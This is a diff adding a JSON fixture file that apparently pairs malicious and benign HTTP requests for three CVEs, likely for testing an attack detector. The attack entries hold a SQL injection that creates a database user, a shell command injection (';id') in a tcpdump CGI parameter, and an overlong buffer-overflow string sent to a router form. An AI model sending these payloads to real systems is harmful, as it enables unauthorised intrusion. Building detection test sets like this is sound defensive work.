@@ -1,0 +1,65 @@
+[
+  {
+    "id": "CVE-2026-160777",
+    "cases": [
+      {
+        "attack": {
+          "method": "POST",
+          "url": "/api/Tickets?_isimport=true&_importtype=slack",
+          "body": "{\"extra_actions\":[{\"asset\":{\"custom_fields\":[{\"sqllookup\":\"EXEC sp_executesql N'CREATE USER hack'\"}]}}]}",
+          "headers": {
+            "Content-Type": "application/json"
+          }
+        },
+        "normal": {
+          "method": "POST",
+          "url": "/api/Tickets?_isimport=false&_importtype=email",
+          "body": "{\"subject\":\"Test Ticket\",\"description\":\"Hello\"}",
+          "headers": {
+            "Content-Type": "application/json"
+          }
+        }
+      }
+    ]
+  },
+  {
+    "id": "CVE-2026-162750",
+    "cases": [
+      {
+        "attack": {
+          "method": "GET",
+          "url": "/tcpdump.cgi?iface=eth0;id",
+          "body": null,
+          "headers": {}
+        },
+        "normal": {
+          "method": "GET",
+          "url": "/tcpdump.cgi?iface=eth0",
+          "body": null,
+          "headers": {}
+        }
+      }
+    ]
+  },
+  {
+    "id": "CVE-2026-162950",
+    "cases": [
+      {
+        "attack": {
+          "method": "POST",
+          "url": "/goform/WifiExtraSet",
+          "body": "wpapsk_crypto=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+          "headers": {
+            "Content-Type": "application/x-www-form-urlencoded"
+          }
+        },
+        "normal": {
+          "method": "GET",
+          "url": "/goform/WifiExtraSet?x=1",
+          "body": null,
+          "headers": {}
+        }
+      }
+    ]
+  }
+]
